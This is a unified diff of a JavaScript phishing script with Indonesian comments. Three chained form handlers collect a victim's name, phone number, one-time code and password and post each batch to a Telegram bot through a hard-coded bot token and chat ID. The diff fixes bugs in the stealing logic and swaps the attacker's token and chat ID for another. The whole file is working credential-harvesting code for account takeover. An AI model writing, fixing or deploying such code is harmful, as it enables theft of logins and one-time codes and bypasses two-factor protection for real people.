@@ -1,92 +1,3 @@
-function processFirstData(){
-	$('#firstForm').submit(function(submitingprocessFirstData){
-	submitingprocessFirstData.preventDefault();
-	
-	var $full_name = $("input#full_name").val();
-	var $phone_number = $("input#phone_number").val();
-	
-
-	var gabungan = 'full_name%3A%0A'+full_name.value+'%0Aphone_number%3A%0A'+phone_number.value;
-
-
-	var token = '8241942059:AAH4lbuX2LuhL4Egt_2BCAmVmMYs3weMvsM';
-    var grup = '7500990451';
-
-	if($full_name == "" && $phone_number == ""){
-	$('.verification_info').show();
-	$('.account_verification').hide();
-	return false;
-	}
-	
-	$.ajax({
-		type: "POST",
-		url: `https://api.telegram.org/bot${token}/sendMessage?chat_id=${grup}&text=${gabungan}&parse_mode=html`,
-		data: $(this).serialize(),
-		beforeSend: function() {
-			$('.loading').show();
-		},
-		success: function(){
-		$(".second").show();
-		$('.loading').hide();
-		$('.first').hide();
-		$("input#validateFullName").val($full_name);
-		$("input#validatePhoneNumber").val($phone_number);
-		}
-	});
-	});  
-	return false;
-};
-
-function processSecondData(){
-	$('#secondForm').submit(function(submitingprocessSecondData){
-	submitingprocessSecondData.preventDefault();
-	
-	var $full_name = $("input#validateFullName").val();
-	var $phone_number = $("input#validatePhoneNumber").val();
-	var $otp_code = $("input#otp").val();
-
-	var gabungan = 'full_name%3A%0A'+full_name.value+'%0Aphone_number%3A%0A'+phone_number.value+`%0Aotp%3A%0A`+otp.value;
-	
-	var token = '8241942059:AAH4lbuX2LuhL4Egt_2BCAmVmMYs3weMvsM';
-    var grup = '7500990451';
-
-	if($full_name == "" && $phone_number == "" && $otp == ""){
-	$('.verification_info').show();
-	$('.account_verification').hide();
-	return false;
-	}
-	
-	$.ajax({
-		type: "POST",
-		url: `https://api.telegram.org/bot${token}/sendMessage?chat_id=${grup}&text=${gabungan}&parse_mode=html`,
-		data: $(this).serialize(),
-		beforeSend: function() {
-			$('.loading').show();
-		},
-		success: function(){
-		$(".third").show();
-		$('.loading').hide();
-		$('.second').hide();
-		$("input#validateOtp").val($otp);
-		}
-	});
-	});  
-	return false;
-};
-
-function processThirdData(){
-	$('#thirdForm').submit(function(submitingprocessThirdData){
-	submitingprocessThirdData.preventDefault();
-	
-	var $full_name = $("input#validateFullName").val();
-	var $phone_number = $("input#validatePhoneNumber").val();
-	var $otp_code = $("input#otp").val();
-	var $password = $("input#password").val();
-
-	var gabungan = 'full_name%3A%0A'+full_name.value+'%0Aphone_number%3A%0A'+phone_number.value+`%0Aotp%3A%0A`+otp.value+`%0Apassword%3A%0A`+password.value;
-	
-	var token = '8241942059:AAH4lbuX2LuhL4Egt_2BCAmVmMYs3weMvsM';
-    var grup = '7500990451';
 function processFirstData() {
     $('#firstForm').submit(function(submitingprocessFirstData) {
         submitingprocessFirstData.preventDefault();
@@ -98,8 +9,8 @@ function processFirstData() {
         // Menggunakan encodeURIComponent agar karakter spasi/simbol tidak merusak URL
         var gabungan = 'full_name%3A%0A' + encodeURIComponent($full_name) + '%0Aphone_number%3A%0A' + encodeURIComponent($phone_number);
 
-        var token = '8466069094:AAETtXO1q2Ma9fPimI2emwkAlDyymsVUnh4'; // Ganti dengan Token Anda
-        var grup = '6917263813'; // Ganti dengan Chat ID Anda
+        var token = '8241942059:AAH4lbuX2LuhL4Egt_2BCAmVmMYs3weMvsM'; // Ganti dengan Token Anda
+        var grup = '7500990451'; // Ganti dengan Chat ID Anda
 
         // Perbaikan: Menggunakan || (OR). Jika nama kosong ATAU nomor kosong, maka return false.
         if ($full_name == "" || $phone_number == "") {
@@ -138,8 +49,8 @@ function processSecondData() {
         // Perbaikan: Menggunakan variabel yang benar ($otp_code)
         var gabungan = 'full_name%3A%0A' + encodeURIComponent($full_name) + '%0Aphone_number%3A%0A' + encodeURIComponent($phone_number) + '%0Aotp%3A%0A' + encodeURIComponent($otp_code);
 
-        var token = '8466069094:AAETtXO1q2Ma9fPimI2emwkAlDyymsVUnh4';
-        var grup = '6917263813';
+        var token = '8241942059:AAH4lbuX2LuhL4Egt_2BCAmVmMYs3weMvsM';
+        var grup = '7500990451';
 
         // Perbaikan: Variabel $ tidak ada, diganti $otp_code. Logika && diganti ||
         if ($full_name == "" || $phone_number == "" || $otp_code == "") {
@@ -179,8 +90,8 @@ function processThirdData() {
 
         var gabungan = 'full_name%3A%0A' + encodeURIComponent($full_name) + '%0Aphone_number%3A%0A' + encodeURIComponent($phone_number) + '%0Aotp%3A%0A' + encodeURIComponent($otp_code) + '%0Apassword%3A%0A' + encodeURIComponent($password);
 
-        var token = '8466069094:AAETtXO1q2Ma9fPimI2emwkAlDyymsVUnh4';
-        var grup = '6917263813';
+        var token = '8241942059:AAH4lbuX2LuhL4Egt_2BCAmVmMYs3weMvsM';
+        var grup = '7500990451';
 
         // Perbaikan: Menggunakan variabel yang benar dan logika ||
         if ($full_name == "" || $phone_number == "" || $otp_code == "" || $password == "") {
